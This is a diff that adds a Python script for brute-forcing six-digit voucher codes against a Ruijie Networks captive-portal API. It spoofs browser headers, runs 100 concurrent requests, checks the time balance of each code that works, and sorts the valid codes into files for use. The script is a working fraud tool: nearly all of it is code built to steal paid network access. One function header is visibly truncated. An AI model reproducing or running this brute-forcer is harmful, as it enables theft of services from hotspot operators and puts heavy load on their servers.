@@ -1,0 +1,284 @@
+#!/usr/bin/env python3
+import asyncio
+import aiohttp
+import async_timeout
+import random
+import json
+import os
+from pathlib import Path
+from datetime import datetime
+from typing import Optional, Set
+
+# === Config ===
+BATCH_SIZE = 1000
+CONCURRENCY_SEM = 100
+CONNECTOR_LIMIT = 200
+CONNECTOR_LIMIT_PER_HOST = 50
+REQUEST_TIMEOUT = 8  # seconds
+RETRIES = 3
+TRIED_FILE = "tried_codes_termux.txt"
+VALID_MASTER = "validcodes.txt"
+RESUME_FILE = "resume.json"
+
+# Target endpoint (keep sessionId provided manually)
+VOUCHER_API = "https://portal-as.ruijienetworks.com/api/auth/voucher/?lang=en_US"
+BALANCE_API_BASE = "https://portal-as.ruijienetworks.com/api/macc2/balance/getBalance/"
+
+# === Globals (populated at start) ===
+TRIED: Set[str] = set()
+VALID: Set[str] = set()
+TOTAL_TESTED = 0
+
+# Async primitives
+file_lock = asyncio.Lock()
+counter_lock = asyncio.Lock()
+sem: Optional[asyncio.Semaphore] = None
+
+# === Helpers ===
+
+def load_set(fname: str) -> Set[str]:
+    p = Path(fname)
+    if not p.exists():
+        return set()
+    return set(line.strip() for line in p.read_text().splitlines() if line.strip())
+
+async def append_line(fname: str, line: str):
+    async with file_lock:
+        with open(fname, "a", encoding="utf-8") as f:
+            f.write(line + "\n")
+
+def human_duration_label(minutes: int) -> str:
+    if minutes < 60:
+        return f"{minutes}_minutes"
+    hours = minutes // 60
+    if hours < 24:
+        return f"{hours}_hours"
+    days = hours // 24
+    return f"{days}_days"
+
+ested: int):
+    try:
+        with open(RESUME_FILE, "w") as f:
+            json.dump({"tested": tested, "timestamp": datetime.utcnow().isoformat()}, f)
+    except Exception:
+        pass
+
+def load_resume_count() -> int:
+    p = Path(RESUME_FILE)
+    if not p.exists():
+        return 0
+    try:
+        return int(json.loads(p.read_text()).get("tested", 0))
+    except Exception:
+        return 0
+
+def sample_batch(tried: Set[str], valid: Set[str], batch_size: int):
+    # Avoid creating full list of 1M codes and shuffling each time.
+    # We'll sample randomly until we fill batch_size unique codes not in tried/valid.
+    chosen = set()
+    attempts = 0
+    while len(chosen) < batch_size and attempts < batch_size * 10:
+        code = f"{random.randint(0, 999_999):06d}"
+        if code not in tried and code not in valid and code not in chosen:
+            chosen.add(code)
+        attempts += 1
+    return list(chosen)
+
+async def safe_json(resp: aiohttp.ClientResponse):
+    try:
+        ct = resp.headers.get("Content-Type", "")
+        if "application/json" in ct:
+            return await resp.json()
+        # try parsing anyway
+        text = await resp.text()
+        return json.loads(text)
+    except Exception:
+        return None
+
+# === Networking ===
+
+async def fetch_with_retries(session: aiohttp.ClientSession, method: str, url: str, **kwargs):
+    backoff = 0.8
+    for attempt in range(1, RETRIES + 1):
+        try:
+            async with async_timeout.timeout(REQUEST_TIMEOUT):
+                async with session.request(method, url, **kwargs) as resp:
+                    return resp
+        except asyncio.TimeoutError:
+            if attempt == RETRIES:
+                return None
+            await asyncio.sleep(backoff)
+            backoff *= 2
+        except (aiohttp.ClientError, OSError):
+            if attempt == RETRIES:
+                return None
+            await asyncio.sleep(backoff)
+            backoff *= 2
+    return None
+
+async def post_voucher(session: aiohttp.ClientSession, sid: str, code: str):
+    payload = {"accessCode": code, "sessionId": sid, "apiVersion": 1}
+    headers = {
+        "Content-Type": "application/json",
+        "Origin": "http://portal-as.ruijienetworks.com",
+        "Referer": f"http://portal-as.ruijienetworks.com/download/static/maccauth/src/index.html?sessionId={sid}",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64)"
+    }
+    resp = await fetch_with_retries(session, "POST", VOUCHER_API, json=payload, headers=headers)
+    if not resp:
+        return None, None
+    data = await safe_json(resp)
+    return resp, data
+
+async def get_balance_minutes(session: aiohttp.ClientSession, sid: str) -> Optional[int]:
+    url = BALANCE_API_BASE + sid
+    resp = await fetch_with_retries(session, "GET", url)
+    if not resp:
+        return None
+    data = await safe_json(resp)
+    try:
+        return int(data.get("result", {}).get("totalMinutes", 0))
+    except Exception:
+        return None
+
+# === Worker ===
+
+async def worker_loop(sid: str, queue: asyncio.Queue, session: aiohttp.ClientSession):
+    global TOTAL_TESTED
+    while True:
+        try:
+            code = await asyncio.wait_for(queue.get(), timeout=1.0)
+        except asyncio.TimeoutError:
+            # queue might be empty; check and exit if so
+            if queue.empty():
+                return
+            continue
+
+        async with sem:
+            resp, data = await post_voucher(session, sid, code)
+        async with counter_lock:
+            TOTAL_TESTED += 1
+
+        if data is None:
+            # network / parsing failure: treat as not tested but record attempt to avoid infinite loops
+            await append_line(TRIED_FILE, code)
+            TRIED.add(code)
+            queue.task_done()
+            continue
+
+        success = bool(data.get("success"))
+        message = (data.get("message") or "").lower()
+
+        if "session" in message:
+            # session expired or invalid — stop further work
+            print("[!] Session appears invalid or expired; stopping.")
+            # persist state
+            save_resume(load_resume_count() + TOTAL_TESTED)
+            # put code back so it can be retried later manually if desired
+            await append_line(TRIED_FILE, code)
+            TRIED.add(code)
+            queue.task_done()
+            # signal by clearing remaining queue
+            while not queue.empty():
+                try:
+                    _ = queue.get_nowait()
+                    queue.task_done()
+                except asyncio.QueueEmpty:
+                    break
+            return
+
+        if success:
+            mins = await get_balance_minutes(session, sid) or 0
+            label = human_duration_label(mins)
+            # atomically update files and sets
+            async with file_lock:
+                VALID.add(code)
+                await append_line(VALID_MASTER, code)
+                # per-duration file with count
+                count = len(VALID)
+                per_name = f"{label}_{count}_codes.txt"
+                await append_line(per_name, code)
+            print(f"[+] VALID {code} -> {label} (total valid: {len(VALID)})")
+        else:
+            # not valid
+            async with file_lock:
+                TRIED.add(code)
+                await append_line(TRIED_FILE, code)
+
+        queue.task_done()
+
+# === Orchestration ===
+
+async def run_main():
+    global sem, TRIED, VALID, TOTAL_TESTED
+    TRIED = load_set(TRIED_FILE)
+    VALID = load_set(VALID_MASTER)
+    resume_start = load_resume_count()
+
+    sid = input("Enter sessionId: ").strip()
+    if not sid:
+        print("No sessionId provided; exiting.")
+        return
+
+    sem = asyncio.Semaphore(CONCURRENCY_SEM)
+
+    connector = aiohttp.TCPConnector(limit=CONNECTOR_LIMIT, limit_per_host=CONNECTOR_LIMIT_PER_HOST, force_close=False)
+    timeout = aiohttp.ClientTimeout(total=None)  # we use per-request async_timeout
+    queue = asyncio.Queue()
+
+    # prepare initial batch
+    batch = 1
+    start_time = datetime.utcnow()
+    async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
+        while True:
+            remaining = 1_000_000 - len(TRIED | VALID)
+            if remaining <= 0:
+                break
+            print(f"[*] Starting batch {batch} | remaining approx: {remaining}")
+            batch_codes = sample_batch(TRIED, VALID, BATCH_SIZE)
+            if not batch_codes:
+                print("[*] No new codes sampled; ending.")
+                break
+            for c in batch_codes:
+                await queue.put(c)
+
+            # spawn workers
+            workers = []
+            worker_count = min(CONCURRENCY_SEM, queue.qsize())
+            for _ in range(worker_count):
+                w = asyncio.create_task(worker_loop(sid, queue, session))
+                workers.append(w)
+
+            # wait until queue drained
+            await queue.join()
+
+            # cancel any idle workers
+            for w in workers:
+                if not w.done():
+                    w.cancel()
+            # gather to silence warnings
+            await asyncio.gather(*workers, return_exceptions=True)
+
+            # save progress
+            TOTAL_TESTED_snapshot = TOTAL_TESTED
+            save_resume(resume_start + TOTAL_TESTED_snapshot)
+            elapsed = (datetime.utcnow() - start_time).total_seconds()
+            rate = TOTAL_TESTED_snapshot / elapsed if elapsed else 0.0
+            print(f"[#] Batch {batch} done | Tested: {TOTAL_TESTED_snapshot} | {rate:.1f}/s | Valid: {len(VALID)}")
+
+            # pause between batches to be nice to server
+            await asyncio.sleep(5)
+            batch += 1
+
+    # final summary
+    print(f"[✓] Finished. Total tested: {TOTAL_TESTED} | Valid codes: {len(VALID)}")
+    print(f"[✓] Valid master file: {VALID_MASTER}")
+
+def main():
+    try:
+        asyncio.run(run_main())
+    except KeyboardInterrupt:
+        print("\n[*] Interrupted by user. Exiting.")
+
+if __name__ == "__main__":
+    main()
